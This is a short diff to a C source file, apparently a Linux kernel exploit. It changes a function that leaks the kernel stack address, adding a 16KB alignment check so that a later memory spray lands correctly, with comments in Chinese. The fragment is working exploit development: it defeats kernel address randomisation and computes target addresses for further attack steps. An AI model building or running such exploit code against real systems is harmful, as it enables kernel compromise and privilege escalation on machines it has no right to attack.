@@ -2540,6 +2540,13 @@ static void leak_own_stack(void)
     close(fd);
     { int _minv = getenv("G12_LEAK_MIN") ? atoi(getenv("G12_LEAK_MIN")) : 8;
       if (!best || bestc < _minv) { printf("[!] W stack leak failed (best=%#lx votes=%d min=%d)\n", best, bestc, _minv); return; } }
+    /* ★A446: 内核栈 16KB 对齐校验（实测 sb=0xffffff8037d2800 这种非对齐值会让喷涂整体错位） */
+    if (best & 0x3fffUL) {
+        mark("stack-misaligned");
+        printf("[!] W stack leak not 16K aligned: %#lx\n", (unsigned long)best);
+        if (getenv("G12_ALLOW_MISALIGN")) { /* 允许继续（调试用） */ }
+        else { best &= ~0x3fffUL; }
+    }
     g_stack_base = best; g_e_est = best + 0x3c38;
     printf("[+] W stack: base=%#lx votes=%d waiter=%#lx\n", best, bestc, g_e_est);
     fflush(stdout);
